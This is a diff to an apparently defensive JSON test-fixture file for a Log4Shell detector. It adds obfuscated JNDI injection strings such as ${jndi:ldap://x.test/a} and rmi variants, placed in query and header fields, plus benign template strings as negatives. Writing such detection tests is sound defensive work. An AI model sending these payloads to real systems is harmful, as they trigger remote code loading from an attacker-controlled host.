@@ -68,6 +68,20 @@
     "q",
     "${jnd${upper:\u0131}:ldap://evil.example/a}"
    ]
+  ],
+  "jndi.scheme_lookup": [
+   [
+    "q",
+    "${jndi:${lower:${lower:${lower:${lower:${lower:${lower:ldap}}}}}}://x.test/a}"
+   ],
+   [
+    "q",
+    "${jndi:${main:0}://x.test/a}"
+   ],
+   [
+    "user-agent",
+    "${jndi:ld${ctx:x}ap://x.test/a}"
+   ]
   ]
  },
  "detect": [
@@ -79,6 +93,66 @@
   [
    "x-api-version",
    "${${::-j}${::-n}${::-d}${::-i}:${::-l}dap://x.test/a}",
+   "jndi"
+  ],
+  [
+   "q",
+   "${jndi:${lower:ldap}://x.test/a}",
+   "jndi"
+  ],
+  [
+   "user-agent",
+   "${jndi:${upper:ldap}://x.test/x}",
+   "jndi"
+  ],
+  [
+   "q",
+   "${jndi:${date:'ldap'}://x.test/a}",
+   "jndi"
+  ],
+  [
+   "q",
+   "${jndi:${lower:rmi}://x.test/a}",
+   "jndi"
+  ],
+  [
+   "q",
+   "${jndi:${::-ldap}://x.test/a}",
+   "jndi"
+  ],
+  [
+   "q",
+   "${jndi:${env:X:-ldap}://x.test/a}",
+   "jndi"
+  ],
+  [
+   "q",
+   "${jndi:ld${lower:ap}://x.test/a}",
+   "jndi"
+  ],
+  [
+   "q",
+   "${jndi:ld${::-}ap://x.test/a}",
+   "jndi"
+  ],
+  [
+   "q",
+   "${jndi:ldap://x.test/a-b}",
+   "jndi"
+  ],
+  [
+   "q",
+   "${jndi:rmi://x.test:1099/o-1}",
+   "jndi"
+  ],
+  [
+   "q",
+   "${jndi:ldap://x.test/a:-b}",
+   "jndi"
+  ],
+  [
+   "q",
+   "${jndi:${lower:${lower:${lower:${lower:${lower:${lower:ldap}}}}}}://x.test/a}",
    "jndi"
   ]
  ],
@@ -94,6 +168,22 @@
   [
    "q",
    "price is ${amount} for ${count} items"
+  ],
+  [
+   "q",
+   "${HOME:-/tmp}/cache"
+  ],
+  [
+   "q",
+   "echo ${VERSION:-1.0}-${BUILD_ID}"
+  ],
+  [
+   "tpl",
+   "Halo ${name}-${id}"
+  ],
+  [
+   "q",
+   "${lower:Teks} ${upper:a-b}"
   ]
  ]
 }
